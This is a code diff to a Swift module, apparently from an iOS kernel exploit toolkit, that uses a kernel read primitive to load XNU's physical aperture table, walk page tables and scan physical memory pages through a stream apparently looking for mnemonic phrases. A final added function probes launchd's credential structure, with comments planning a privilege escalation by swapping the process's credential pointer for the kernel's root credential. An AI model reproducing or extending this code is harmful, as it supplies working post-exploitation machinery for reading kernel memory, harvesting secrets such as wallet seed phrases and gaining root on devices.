@@ -155,7 +155,61 @@ enum HZMem {
     /// 不打印日志的 translateVA（扫描每页时用）；每级检查 PA 是否落在 RAM 区间，非法则记录并返回 0
     static var badPTEs: [String] = []
     static var lastEnts: [UInt64] = [0, 0, 0]
-    static func inPhysRAM(_ pa: UInt64) -> Bool { pa >= 0x800000000 && pa < 0x900000000 }
+    // MARK: - XNU physical aperture（Terminus 的 socket aperture 表）
+    struct ApRange { var pa: UInt64; var va: UInt64; var pages: UInt64 }
+    static var apRanges: [ApRange] = []
+    static let pageSize16K: UInt64 = 0x4000
+
+    /// 读 Terminus layout 的 socketApertureCountPointer / socketApertureTablePointer，
+    /// 取得本次 boot 的 XNU physical aperture 分段表（pa, va, pages）。这是 physmap 读取的合法范围来源。
+    static func loadApertures(log: (String) -> Void) -> Bool {
+        var layout = KRWKernelLayout()
+        let rc = krw_resolved_layout(&layout)
+        let slide = krw_info().kernelSlide
+        guard rc == 0, layout.socketApertureCountPointer != 0, layout.socketApertureTablePointer != 0 else {
+            log("HZMem: APERTURE layout unavailable rc=\(rc)")
+            return false
+        }
+        var countPtr: UInt64 = 0
+        guard krw_kreadbuf(layout.socketApertureCountPointer + slide, &countPtr, 8) == 0, countPtr != 0 else {
+            log("HZMem: APERTURE count ptr read fail")
+            return false
+        }
+        var count: UInt64 = 0
+        guard krw_kreadbuf(countPtr, &count, 8) == 0, count > 0, count <= 64 else {
+            log("HZMem: APERTURE bad count=\(count)")
+            return false
+        }
+        var tablePtr: UInt64 = 0
+        guard krw_kreadbuf(layout.socketApertureTablePointer + slide, &tablePtr, 8) == 0, tablePtr != 0 else {
+            log("HZMem: APERTURE table ptr read fail")
+            return false
+        }
+        var out: [ApRange] = []
+        for i in 0..<Int(count) {
+            let e = tablePtr + UInt64(i) * 24
+            var pa: UInt64 = 0, rawVa: UInt64 = 0, pages: UInt64 = 0
+            if krw_kreadbuf(e, &pa, 8) != 0 || krw_kreadbuf(e + 8, &rawVa, 8) != 0 || krw_kreadbuf(e + 16, &pages, 8) != 0 { continue }
+            let va = RCDemoPointerForAccess(rawVa)
+            if pa == 0 || va == 0 || pages == 0 || pages > 0x100000 { continue }
+            if (pa & 0x3FFF) != 0 { continue }
+            out.append(ApRange(pa: pa, va: va, pages: pages))
+            log(String(format: "HZMem: APERTURE[%d] pa=0x%llx va=0x%llx pages=%llu (%.1f MB)", i, pa, va, pages, Double(pages) * 16384.0 / 1048576.0))
+        }
+        apRanges = out
+        log("HZMem: APERTURE loaded ranges=\(out.count) of \(count)")
+        return !out.isEmpty
+    }
+
+    /// PA → 本次 boot 的有效 kernel alias（physical aperture 内）；不在 managed 范围内返回 0
+    static func aliasFor(_ pa: UInt64) -> UInt64 {
+        for r in apRanges {
+            if pa >= r.pa && pa < r.pa + r.pages * pageSize16K {
+                return r.va + (pa - r.pa)
+            }
+        }
+        return 0
+    }
     static func noteBad(_ va: UInt64, _ ents: [UInt64], _ pa: UInt64) {
         if badPTEs.count < 16 {
             badPTEs.append(String(format: "bad va=0x%llx L1=0x%llx L2=0x%llx L3=0x%llx pa=0x%llx", va, ents[0], ents[1], ents[2], pa))
@@ -179,18 +233,19 @@ enum HZMem {
                 if i == 0 { pa = (ent & 0x0000FFFFC0000000) | (va & 0x3FFFFFFF) }
                 else if i == 1 { pa = (ent & 0x0000FFFFFFE00000) | (va & 0x1FFFFFF) }
                 else { return 0 }
-                if !inPhysRAM(pa) { noteBad(va, ents, pa); return 0 }
+                if aliasFor(pa & ~UInt64(0x3FFF)) == 0 { noteBad(va, ents, pa); return 0 }
                 return pa
             }
             if type != 3 { return 0 }
             let pa = ent & 0x0000FFFFFFFFC000
             if i == shifts.count - 1 {
                 let full = pa | (va & 0x3FFF)
-                if !inPhysRAM(full) { noteBad(va, ents, full); return 0 }
+                if aliasFor(pa) == 0 { noteBad(va, ents, full); return 0 }
                 return full
             }
-            if !inPhysRAM(pa) { noteBad(va, ents, pa); return 0 }
-            table = pa + K
+            let alias = aliasFor(pa)
+            if alias == 0 { noteBad(va, ents, pa); return 0 }
+            table = alias
         }
         return 0
     }
@@ -206,6 +261,10 @@ enum HZMem {
         _ = krw_kreadbuf(pmap + 8, &ttep, 8)
         let K = tte &- ttep
         log("HZMem: MEMSCAN start tte=0x\(String(format: "%016llx", tte)) ttep=0x\(String(format: "%016llx", ttep)) K=0x\(String(format: "%016llx", K))")
+        if apRanges.isEmpty {
+            let ok = loadApertures(log: log)
+            if !ok { log("HZMem: MEMSCAN apertures unavailable — refusing to read physmap"); return [] }
+        }
         badPTEs.removeAll()
         let st = MnemonicStream()
         var entries = 0, pagesTried = 0, pagesRead = 0, bytesRead = 0
@@ -231,11 +290,14 @@ enum HZMem {
                             let e = lastEnts
                             log("HZMem: MEMSCAN page #\(pagesTried) va=\(String(format: "0x%016llx", va)) pa=\(String(format: "0x%016llx", pa)) L1=\(String(format: "0x%016llx", e[0])) L2=\(String(format: "0x%016llx", e[1])) L3=\(String(format: "0x%016llx", e[2]))")
                         }
-                        var page = [UInt8](repeating: 0, count: 0x4000)
-                        if krw_kreadbuf(pa + K, &page, 0x4000) == 0 {
-                            st.feed(page)
-                            pagesRead += 1
-                            bytesRead += 0x4000
+                        let alias = aliasFor(pa & ~UInt64(0x3FFF)) | (pa & 0x3FFF)
+                        if alias != 0 {
+                            var page = [UInt8](repeating: 0, count: 0x4000)
+                            if krw_kreadbuf(alias, &page, 0x4000) == 0 {
+                                st.feed(page)
+                                pagesRead += 1
+                                bytesRead += 0x4000
+                            }
                         }
                     }
                     va += 0x4000
@@ -300,7 +362,8 @@ enum HZMem {
         log(String(format: "HZMem: transl %@ va=0x%016llx -> pa=0x%016llx", label, va, pa))
         if pa != 0 {
             var buf = [UInt8](repeating: 0, count: 32)
-            let rc = krw_kreadbuf(pa + K, &buf, 32)
+            let alias = aliasFor(pa & ~UInt64(0x3FFF)) | (pa & 0x3FFF)
+            let rc = alias != 0 ? krw_kreadbuf(alias, &buf, 32) : -1
             let hex = buf.map { String(format: "%02x", $0) }.joined()
             let asc = String(bytes: buf.map { ($0 >= 0x20 && $0 < 0x7f) ? $0 : UInt8(0x2e) }, encoding: .ascii) ?? ""
             log("HZMem: transl \(label) content rc=\(rc) hex=\(hex) ascii=[\(asc)]")
@@ -456,5 +519,26 @@ enum HZMem {
             cur = RCDemoPointerForAccess(nxt)
         }
         return out.joined(separator: "\n")
+    }
+
+    /// 只读侦察：pid 1 (launchd) 的 proc → proc_ro → ucred，确认其 cr_uid==0 且指针可读。
+    /// 用于评估“指针替换法”：让我们的 proc->ucred 指向内核 root cred，而不是改写 cred 字段。
+    static func reconPid1(log: (String) -> Void) {
+        var proc: UInt64 = 0
+        guard RCDemoResolveProcByPID(1, &proc), proc != 0 else {
+            log("HZMem: PID1 proc resolve failed")
+            return
+        }
+        var roRaw: UInt64 = 0
+        guard krw_kreadbuf(proc + 0x18, &roRaw, 8) == 0 else { log("HZMem: PID1 proc_ro read fail"); return }
+        let ro = RCDemoPointerForAccess(roRaw)
+        log(String(format: "HZMem: PID1 proc=0x%016llx proc_ro=0x%016llx", proc, ro))
+        guard ro != 0 else { return }
+        var ucRaw: UInt64 = 0
+        guard krw_kreadbuf(ro + 0x30, &ucRaw, 8) == 0 else { log("HZMem: PID1 ucred read fail"); return }
+        let uc = RCDemoPointerForAccess(ucRaw)
+        var uid: UInt32 = 0xdeadbeef
+        if uc != 0 { _ = krw_kreadbuf(uc + 0x18, &uid, 4) }
+        log(String(format: "HZMem: PID1 ucred=0x%016llx raw=0x%016llx cr_uid=%u", uc, ucRaw, uid))
     }
 }
